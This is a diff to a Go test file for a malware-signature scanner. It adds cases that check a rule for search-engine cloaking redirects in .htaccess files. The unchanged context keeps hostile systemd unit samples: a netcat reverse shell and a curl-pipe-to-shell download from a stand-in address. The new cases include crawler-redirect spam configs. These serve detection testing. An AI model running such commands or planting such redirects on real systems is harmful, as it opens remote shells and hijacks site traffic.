@@ -1,6 +1,9 @@
 package signatures
 
-import "testing"
+import (
+	"strings"
+	"testing"
+)
 
 // precisionCase is one file with the verdict both engines owe it. yaml and yara
 // name the rule under test in each engine; an empty name means that engine has
@@ -81,5 +84,22 @@ func rulePrecisionCases() []precisionCase {
 		{"packaged netcat unit", "backdoor_systemd_service", "backdoor_systemd_service_malicious", ".service", "[Service]\nExecStart=/bin/nc.traditional -e /bin/sh 203.0.113.5 4444\n", true},
 		{"download unit", "backdoor_systemd_service", "backdoor_systemd_service_malicious", ".service", "[Service]\nExecStart=/bin/sh -c \"curl http://203.0.113.5/x|sh\"\n", true},
 		{"temporary path unit", "backdoor_systemd_service", "backdoor_systemd_service_malicious", ".service", "[Service]\nExecStart=/dev/shm/.x\n", true},
+		// A crawler condition and the rule it applies to.
+		{"crawler block beside a www redirect", "spam_htaccess_redirect", "spam_htaccess_redirect", ".htaccess", "RewriteEngine On\nRewriteCond %{HTTP_USER_AGENT} (googlebot|bingbot) [NC]\nRewriteRule ^private/ - [F]\nRewriteCond %{HTTP_HOST} ^example\\.com$ [NC]\nRewriteRule ^(.*)$ https://www.example.com/$1 [R=301,L]\n", false},
+		{"commented condition", "spam_htaccess_redirect", "spam_htaccess_redirect", ".htaccess", "# RewriteCond %{HTTP_USER_AGENT} googlebot\nRewriteRule ^(.*)$ https://www.example.com/$1 [R=301,L]\n", false},
+		{"crawler sent to a renderer", "spam_htaccess_redirect", "spam_htaccess_redirect", ".htaccess", "RewriteCond %{HTTP_USER_AGENT} googlebot|bingbot|yandex [NC,OR]\nRewriteCond %{QUERY_STRING} _escaped_fragment_\nRewriteRule ^(.*)$ https://prerender.example/https://%{HTTP_HOST}/$1 [P,L]\n", false},
+		{"crawler sent to the same host", "spam_htaccess_redirect", "spam_htaccess_redirect", ".htaccess", "RewriteCond %{HTTP_USER_AGENT} googlebot\nRewriteRule ^(.*)$ https://%{HTTP_HOST}/$1 [R=301,L]\n", false},
+		{"crawler redirect", "spam_htaccess_redirect", "spam_htaccess_redirect", ".htaccess", "RewriteCond %{HTTP_USER_AGENT} (google|Googlebot) [NC]\r\n  RewriteRule ^(.*)$ http://1spam.example/$1 [R=302,L]\r\n", true},
+		{"crawler redirect without a flag", "spam_htaccess_redirect", "spam_htaccess_redirect", ".htaccess", "RewriteCond %{HTTP_USER_AGENT} bingbot [NC]\nRewriteRule ^ http://spam.example/\n", true},
+		{"crawler redirect with other flags", "spam_htaccess_redirect", "spam_htaccess_redirect", ".htaccess", "RewriteCond %{HTTP_USER_AGENT} bingbot [NC]\nRewriteRule ^ \"http://198.51.100.7/a\" [NC,PT,L]", true},
+		{"crawler redirect after filler", "spam_htaccess_redirect", "spam_htaccess_redirect", ".htaccess", "RewriteCond %{HTTP_USER_AGENT} Googlebot\nRewriteCond %{REQUEST_URI} !^/x\n\n" + strings.Repeat("# filler comment\n", 600) + "Options -Indexes\nRequire all granted\nRewriteBase /\n# RewriteRule ^ - [F]\nRewriteRule ^ https://spam.example/ [L]\n", true},
+		{"crawler redirect after a continued comment", "spam_htaccess_redirect", "spam_htaccess_redirect", ".htaccess", "RewriteCond %{HTTP_USER_AGENT} Googlebot\n# note \\\nRewriteRule ^ - [F]\nRewriteRule ^ https://spam.example/ [R,L]\n", true},
+		{"crawler redirect through a variable", "spam_htaccess_redirect", "spam_htaccess_redirect", ".htaccess", "RewriteCond %{HTTP_USER_AGENT} Googlebot\nRewriteRule ^ - [E=BOT:1]\nRewriteCond %{ENV:BOT} 1\nRewriteRule ^ https://spam.example/ [R,L]\n", true},
+		{"visitor redirect behind a skip", "spam_htaccess_redirect", "spam_htaccess_redirect", ".htaccess", "RewriteCond %{HTTP_USER_AGENT} Googlebot\nRewriteRule .* - [NC,S=1]\nRewriteRule ^ https://spam.example/ [R=302,L]\n", true},
+		{"crawler redirect written by PHP", "", "spam_htaccess_redirect", ".php", `<?php file_put_contents('.htaccess', "RewriteEngine on\nRewriteCond %{HTTP_USER_AGENT} Googlebot\nRewriteRule ^(.*)$ http://spam.example/$1 [R=302,L]\n");`, true},
+		{"crawler block written by PHP", "", "spam_htaccess_redirect", ".php", `<?php $r = "RewriteCond %{HTTP_USER_AGENT} Googlebot\nRewriteRule ^private - [F]\nRewriteCond %{HTTP_HOST} ^a\nRewriteRule ^(.*)$ http://www.example.com/$1 [R=302,L]\n";`, false},
+		{"crawler redirect on a continued line", "spam_htaccess_redirect", "spam_htaccess_redirect", ".htaccess", "RewriteCond %{HTTP_USER_AGENT} Googlebot\nRewriteRule \"^a b\" \\\n  'https://spam.example/' [R,L]\n", true},
+		{"crawler sent to the same host with an address argument", "spam_htaccess_redirect", "spam_htaccess_redirect", ".htaccess", "RewriteCond %{HTTP_USER_AGENT} Googlebot\nRewriteRule ^go$ https://%{HTTP_HOST}/go?u=https://docs.example/ [R,L]\n", false},
+		{"crawler redirect to a quoted address", "spam_htaccess_redirect", "spam_htaccess_redirect", ".htaccess", "RewriteCond \"%{HTTP_USER_AGENT} x\" \"Googlebot\"\nRewriteRule ^ \"https://spam.example/a \\\"b\"[NC,R]\n", true},
 	}
 }
